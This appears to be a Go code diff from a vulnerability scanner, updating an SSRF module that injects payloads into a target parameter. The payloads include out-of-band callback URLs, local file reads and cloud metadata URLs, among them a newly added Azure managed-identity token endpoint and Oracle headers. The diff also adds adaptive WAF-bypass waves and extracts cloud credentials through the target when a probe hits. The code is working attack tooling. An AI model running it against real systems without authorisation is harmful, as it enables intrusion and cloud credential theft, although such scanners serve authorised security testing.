@@ -5,17 +5,33 @@ import (
 	"fmt"
 	"net/http"
 	"net/url"
+	"os"
 	"regexp"
 	"strings"
 	"time"
 
+	"github.com/Autumn-27/artex/config"
 	"github.com/Autumn-27/artex/payload"
 )
 
 var (
-	reK8sJWT = regexp.MustCompile(`eyJ[A-Za-z0-9_-]{15,}\.eyJ[A-Za-z0-9_-]{15,}\.[A-Za-z0-9_-]{15,}`)
-	reAWSAMI = regexp.MustCompile(`(?i)\bami-[0-9a-f]{8,17}\b`)
+	reK8sJWT = regexp.MustCompile(`eyJ[A-Za-z0-9_-]{6,}\.eyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{16,}={0,2}`)
+	reAWSAMI = regexp.MustCompile(`\bami-[0-9a-f]{8,17}\b`)
 )
+
+func ssrfAllowInternalTargets() bool {
+	return config.AllowInternalTargets() ||
+		strings.TrimSpace(os.Getenv("ARTEX_ALLOW_INTERNAL_TARGETS")) == "1" ||
+		strings.TrimSpace(os.Getenv("ARTEX_ALLOW_PRIVATE_LAB")) == "1"
+}
+
+func looksLikeHTMLResponse(body string) bool {
+	low := strings.ToLower(body)
+	if len(low) > 4096 {
+		low = low[:4096]
+	}
+	return strings.Contains(low, "<!doctype html") || strings.Contains(low, "<html") || strings.Contains(low, "<body")
+}
 
 // SSRFOOB 是外带回连的接入面：工具层用 listener.Manager 实现它（起临时监听、
 // 按超时查会话 Preview 是否含 token），validators 包保持纯函数。
@@ -47,17 +63,14 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 	var probes []ProbeResult
 	wafBlocked := false
 	rateLimited := false
+	var retryAfterMs int64
+	_ = ssrfAllowInternalTargets()
 
 	// 1) OOB 回连（最优先，含 URL 解析差异与白名单绕过形态；命中即结束）
 	if oob.Base != "" && oob.WaitOOB != nil {
 		oobURL := oob.Base + "/" + token
-		st0, _, _, _, _ := doSpecProbe(ctx, client, targetURL, param, oobURL, spec)
-		if st0 == http.StatusTooManyRequests {
-			rateLimited = true
-		}
-		if isWAFBlockStatus(st0) {
-			wafBlocked = true
-		}
+		st0, _, hdr0, _, _ := doSpecProbe(ctx, client, targetURL, param, oobURL, spec)
+		trackProbeTelemetry(st0, hdr0, &wafBlocked, &rateLimited, &retryAfterMs)
 		uTarget, _ := url.Parse(targetURL)
 		trustedHost := ""
 		if uTarget != nil {
@@ -71,13 +84,8 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 			CallbackURL: oob.Base,
 		}) {
 			if strings.Contains(cand.Payload, token) {
-				stC, _, _, _, _ := doSpecProbe(ctx, client, targetURL, param, cand.Payload, spec)
-				if stC == http.StatusTooManyRequests {
-					rateLimited = true
-				}
-				if isWAFBlockStatus(stC) {
-					wafBlocked = true
-				}
+				stC, _, hdrC, _, _ := doSpecProbe(ctx, client, targetURL, param, cand.Payload, spec)
+				trackProbeTelemetry(stC, hdrC, &wafBlocked, &rateLimited, &retryAfterMs)
 			}
 		}
 		for _, alt := range oob.AltBases {
@@ -89,17 +97,19 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 			if (strings.HasPrefix(alt, "http://") || strings.HasPrefix(alt, "https://")) && !strings.Contains(alt, token) {
 				altPayload = strings.TrimRight(alt, "/") + "/" + token
 			}
-			stA, _, _, _, _ := doSpecProbe(ctx, client, targetURL, param, altPayload, spec)
-			if stA == http.StatusTooManyRequests {
-				rateLimited = true
-			}
-			if isWAFBlockStatus(stA) {
-				wafBlocked = true
-			}
+			stA, _, hdrA, _, _ := doSpecProbe(ctx, client, targetURL, param, altPayload, spec)
+			trackProbeTelemetry(stA, hdrA, &wafBlocked, &rateLimited, &retryAfterMs)
 		}
 		for _, cp := range spec.CustomPayloads {
 			if cp != "" {
-				_, _, _, _, _ = doSpecProbe(ctx, client, targetURL, param, strings.ReplaceAll(cp, "__OAST_URL__", oobURL), spec)
+				stCP, _, hdrCP, _, _ := doSpecProbe(ctx, client, targetURL, param, strings.ReplaceAll(cp, "__OAST_URL__", oobURL), spec)
+				trackProbeTelemetry(stCP, hdrCP, &wafBlocked, &rateLimited, &retryAfterMs)
+			}
+		}
+		for _, hp := range spec.HintPayloads {
+			if hp != "" {
+				stHP, _, hdrHP, _, _ := doSpecProbe(ctx, client, targetURL, param, strings.ReplaceAll(hp, "__OAST_URL__", oobURL), spec)
+				trackProbeTelemetry(stHP, hdrHP, &wafBlocked, &rateLimited, &retryAfterMs)
 			}
 		}
 		wait := oob.Wait
@@ -115,7 +125,50 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 			),
 		})
 		if hit {
-			return finalizeResultFlags(joinProbes("ssrf", token, probes, "OOB 命中：带外执行级证据。"), wafBlocked, rateLimited)
+			return finalizeResultTelemetry(joinProbes("ssrf", token, probes, "OOB 命中：带外执行级证据。"), spec, wafBlocked, rateLimited, retryAfterMs)
+		}
+		if wafBlocked && len(spec.CustomPayloads) == 0 {
+			oobSpec := spec
+			if trustedHost != "" && headerCI(oobSpec.Headers, "Host") == "" {
+				oobSpec = withBypassHeaders(oobSpec, map[string]string{"Host": trustedHost})
+			}
+			budget := resolveWaveBudget(spec, spec.AdaptiveWAFWaves, spec.UnlimitedWAFWaves)
+			seenOOB := map[string]bool{oobURL: true}
+			stagnant := 0
+			sentAny := false
+			for wave := 0; budget.canContinue(ctx, wave, stagnant); wave++ {
+				batch := adaptiveWAFPayloadsWave("ssrf", oobSpec, token, oob.Base, wave, seenOOB)
+				if len(batch) == 0 {
+					stagnant++
+					continue
+				}
+				stagnant = 0
+				for _, av := range batch {
+					if ctx != nil && ctx.Err() != nil {
+						break
+					}
+					if !strings.Contains(av, token) {
+						continue
+					}
+					stW, _, hdrW, _, _ := doSpecProbe(ctx, client, targetURL, param, av, spec)
+					trackProbeTelemetry(stW, hdrW, &wafBlocked, &rateLimited, &retryAfterMs)
+					sentAny = true
+				}
+			}
+			if sentAny {
+				retryWait := wait
+				if retryWait > 4*time.Second {
+					retryWait = 4 * time.Second
+				}
+				hitW := oob.WaitOOB(token, retryWait)
+				probes = append(probes, ProbeResult{
+					Name: "oob_callback_waf_bypass", Injected: oobURL, Hit: hitW,
+					Detail: verdictText(hitW, "WAF 绕过 OOB 变体触发带外回连命中", fmt.Sprintf("WAF 绕过 OOB 复测等待 %s 未见回连", retryWait.Truncate(time.Millisecond))),
+				})
+				if hitW {
+					return finalizeResultTelemetry(joinProbes("ssrf", token, probes, "WAF bypass OOB SSRF confirmed"), spec, wafBlocked, rateLimited, retryAfterMs)
+				}
+			}
 		}
 	}
 
@@ -131,13 +184,11 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		{"file_win", "file:///c:/windows/win.ini", []string{"[fonts]", "[extensions]"}},
 	}
 	for _, fp := range fileProbes {
-		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, fp.value, spec)
-		if st == http.StatusTooManyRequests {
-			rateLimited = true
+		if ctx != nil && ctx.Err() != nil {
+			break
 		}
-		if isWAFBlockStatus(st) {
-			wafBlocked = true
-		}
+		st, body, hdr, _, err := doSpecProbe(ctx, client, targetURL, param, fp.value, spec)
+		trackProbeTelemetry(st, hdr, &wafBlocked, &rateLimited, &retryAfterMs)
 		sigHit := firstDifferentialHit(baseBody, body, fp.value, fp.signals)
 		hit := err == nil && sigHit != ""
 		probes = append(probes, ProbeResult{
@@ -148,7 +199,7 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 			),
 		})
 		if hit {
-			return finalizeResultFlags(joinProbes("ssrf", token, probes, "响应回读型命中：目标把内网/本地资源内容带回了响应。"), wafBlocked, rateLimited)
+			return finalizeResultTelemetry(joinProbes("ssrf", token, probes, "响应回读型命中：目标把内网/本地资源内容带回了响应。"), spec, wafBlocked, rateLimited, retryAfterMs)
 		}
 	}
 
@@ -161,7 +212,8 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 		{"meta_aws_ipv6", "http://[::ffff:169.254.169.254]/latest/meta-data/", []string{"instance-id", "iam/security-credentials"}},
 		{"meta_ecs", "http://169.254.170.2/v2/credentials/", []string{"AccessKeyId", "SecretAccessKey", "RoleArn"}},
 		{"meta_gcp", "http://metadata.google.internal/computeMetadata/v1/", []string{`"projectId"`, `"numericProjectId"`, "service-accounts/"}},
-		{"meta_azure", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", []string{`"subscriptionId"`, `"vmId"`}},
+		{"meta_azure", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", []string{`"subscriptionId"`, `"vmId"`, `"azEnvironment"`}},
+		{"meta_azure_token", "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/", []string{`"access_token"`}},
 		{"meta_alibaba", "http://100.100.100.200/latest/meta-data/", []string{"instance-id", "ram/security-credentials", "owner-account-id"}},
 		{"meta_tencent", "http://metadata.tencentyun.com/latest/meta-data/", []string{"instance-id", "cam/security-credentials"}},
 		{"meta_huawei", "http://169.254.169.254/openstack/latest/meta_data.json", []string{`"availability_zone"`, `"project_id"`}},
@@ -171,27 +223,30 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 	}
 	var creds []CloudCredentials
 	for _, mp := range metaProbes {
+		if ctx != nil && ctx.Err() != nil {
+			break
+		}
 		probeSpec := spec
 		if mp.name == "meta_gcp" {
 			probeSpec = withBypassHeaders(spec, map[string]string{"Metadata-Flavor": "Google"})
-		} else if mp.name == "meta_azure" {
+		} else if mp.name == "meta_azure" || mp.name == "meta_azure_token" {
 			probeSpec = withBypassHeaders(spec, map[string]string{"Metadata": "true"})
+		} else if mp.name == "meta_oracle" && headerCI(spec.Headers, "Authorization") == "" {
+			probeSpec = withBypassHeaders(spec, map[string]string{"Authorization": "Bearer Oracle"})
 		}
-		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, mp.value, probeSpec)
-		if st == http.StatusTooManyRequests {
-			rateLimited = true
-		}
-		if isWAFBlockStatus(st) {
-			wafBlocked = true
-		}
+		st, body, hdr, _, err := doSpecProbe(ctx, client, targetURL, param, mp.value, probeSpec)
+		trackProbeTelemetry(st, hdr, &wafBlocked, &rateLimited, &retryAfterMs)
 		hit := false
 		if err == nil && !strings.Contains(body, mp.value) {
 			if mp.name == "meta_k8s" {
 				jwtMatch := reK8sJWT.FindString(body)
 				hit = jwtMatch != "" && !strings.Contains(baseBody, jwtMatch)
+			} else if mp.name == "meta_azure_token" {
+				hit = firstDifferentialHit(baseBody, body, mp.value, mp.signals) != "" &&
+					(strings.Contains(body, `"token_type"`) || strings.Contains(body, `"expires_in"`) || strings.Contains(body, `"resource"`))
 			} else {
 				hit = firstDifferentialHit(baseBody, body, mp.value, mp.signals) != "" ||
-					(strings.HasPrefix(mp.name, "meta_aws") && reAWSAMI.MatchString(body) && !reAWSAMI.MatchString(baseBody))
+					(strings.HasPrefix(mp.name, "meta_aws") && isAWSMetaBodyHit(baseBody, body))
 			}
 		}
 		probes = append(probes, ProbeResult{
@@ -202,17 +257,17 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 			),
 		})
 		if hit {
-			creds = ProbeCloudMetaViaTarget(ctx, client, targetURL, param, mp.value, mapName(mp.name), spec)
+			creds = ProbeCloudMetaViaTarget(ctx, client, targetURL, param, mp.value, mapName(mp.name), probeSpec)
 			if len(creds) > 0 {
 				r := joinProbes("ssrf", token, probes, "云元数据命中且经目标注入点提取到凭据（见 credentials 字段）。")
 				r.Credentials = creds
-				return finalizeResultFlags(r, wafBlocked, rateLimited)
+				return finalizeResultTelemetry(r, spec, wafBlocked, rateLimited, retryAfterMs)
 			}
-			return finalizeResultFlags(joinProbes("ssrf", token, probes, "云元数据命中：按云凭据泄露路径评估影响（凭据深取未成功，可手动跑完整载荷）。"), wafBlocked, rateLimited)
+			return finalizeResultTelemetry(joinProbes("ssrf", token, probes, "云元数据命中：按云凭据泄露路径评估影响（凭据深取未成功，可手动跑完整载荷）。"), spec, wafBlocked, rateLimited, retryAfterMs)
 		}
 	}
-	if wafBlocked {
-		maxWaves := resolveSpecWaveCount(spec.AdaptiveWAFWaves, spec.UnlimitedWAFWaves, 1)
+	if wafBlocked && len(spec.CustomPayloads) == 0 {
+		budget := resolveWaveBudget(spec, spec.AdaptiveWAFWaves, spec.UnlimitedWAFWaves)
 		seenSSRF := map[string]bool{}
 		wafMetaTargets := []struct {
 			base    string
@@ -221,27 +276,37 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 			vendor  string
 		}{
 			{"http://169.254.169.254/latest/meta-data/", nil, []string{"instance-id", "iam/security-credentials", "root:x:0:0"}, "aws"},
-			{"http://169.254.169.254/metadata/instance?api-version=2021-02-01", map[string]string{"Metadata": "true"}, []string{`"subscriptionId"`, `"vmId"`}, "azure"},
+			{"http://169.254.169.254/metadata/instance?api-version=2021-02-01", map[string]string{"Metadata": "true"}, []string{`"subscriptionId"`, `"vmId"`, `"azEnvironment"`}, "azure"},
 			{"http://metadata.google.internal/computeMetadata/v1/", map[string]string{"Metadata-Flavor": "Google"}, []string{`"projectId"`, `"numericProjectId"`, "service-accounts/"}, "gcp"},
 			{"http://100.100.100.200/latest/meta-data/", nil, []string{"instance-id", "ram/security-credentials", "owner-account-id"}, "alibaba"},
+			{"http://169.254.169.254/opc/v2/instance/", map[string]string{"Authorization": "Bearer Oracle"}, []string{`"compartmentId"`, `"canonicalRegionName"`}, "oracle"},
 		}
-		for wave := 0; wave < maxWaves; wave++ {
+		stagnant := 0
+		for wave := 0; budget.canContinue(ctx, wave, stagnant); wave++ {
 			waveAdded := 0
 			for _, mt := range wafMetaTargets {
+				if ctx != nil && ctx.Err() != nil {
+					break
+				}
 				pSpec := spec
 				if len(mt.hdrs) > 0 {
-					pSpec = withBypassHeaders(spec, mt.hdrs)
+					if mt.vendor == "oracle" && headerCI(spec.Headers, "Authorization") != "" {
+						pSpec = spec
+					} else {
+						pSpec = withBypassHeaders(spec, mt.hdrs)
+					}
 				}
 				batch := adaptiveWAFPayloadsWave("ssrf", pSpec, token, mt.base, wave, seenSSRF)
 				waveAdded += len(batch)
 				for _, av := range batch {
-					st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, av, pSpec)
-					if st == http.StatusTooManyRequests {
-						rateLimited = true
+					if ctx != nil && ctx.Err() != nil {
+						break
 					}
+					st, body, hdr, _, err := doSpecProbe(ctx, client, targetURL, param, av, pSpec)
+					trackProbeTelemetry(st, hdr, nil, &rateLimited, &retryAfterMs)
 					hit := err == nil && !strings.Contains(body, av) &&
 						(firstDifferentialHit(baseBody, body, av, mt.signals) != "" ||
-							(reAWSAMI.MatchString(body) && !reAWSAMI.MatchString(baseBody)))
+							(mt.vendor == "aws" && isAWSMetaBodyHit(baseBody, body)))
 					probes = append(probes, ProbeResult{
 						Name: "ssrf_waf_bypass", Injected: av, Hit: hit,
 						Detail: verdictText(hit, "WAF 自适应 SSRF 变体命中内网/云元数据", "WAF SSRF 变体未命中"),
@@ -251,9 +316,14 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 						if creds := ProbeCloudMetaViaTarget(ctx, client, targetURL, param, av, mt.vendor, pSpec); len(creds) > 0 {
 							r.Credentials = creds
 						}
-						return finalizeResultFlags(r, wafBlocked, rateLimited)
+						return finalizeResultTelemetry(r, spec, wafBlocked, rateLimited, retryAfterMs)
 					}
 				}
+			}
+			if waveAdded == 0 {
+				stagnant++
+			} else {
+				stagnant = 0
 			}
 		}
 	}
@@ -261,7 +331,7 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 	if oob.Note != "" {
 		note = oob.Note
 	}
-	return finalizeResultFlags(joinProbes("ssrf", token, probes, note), wafBlocked, rateLimited)
+	return finalizeResultTelemetry(joinProbes("ssrf", token, probes, note), spec, wafBlocked, rateLimited, retryAfterMs)
 }
 
 // mapName 把探针名映射到云厂商（凭据深取入口用）。
@@ -306,6 +376,20 @@ func firstHit(body string, signals []string) string {
 		}
 	}
 	return ""
+}
+
+func isAWSMetaBodyHit(baseBody, body string) bool {
+	if looksLikeHTMLResponse(body) {
+		return false
+	}
+	if reAWSAMI.MatchString(body) && !reAWSAMI.MatchString(baseBody) {
+		return true
+	}
+	if strings.Contains(body, "ami-launch-index") && strings.Contains(body, "ami-manifest-path") &&
+		(!strings.Contains(baseBody, "ami-launch-index") || !strings.Contains(baseBody, "ami-manifest-path")) {
+		return true
+	}
+	return false
 }
 
 func firstDifferentialHit(baseBody, body, injectedURL string, signals []string) string {
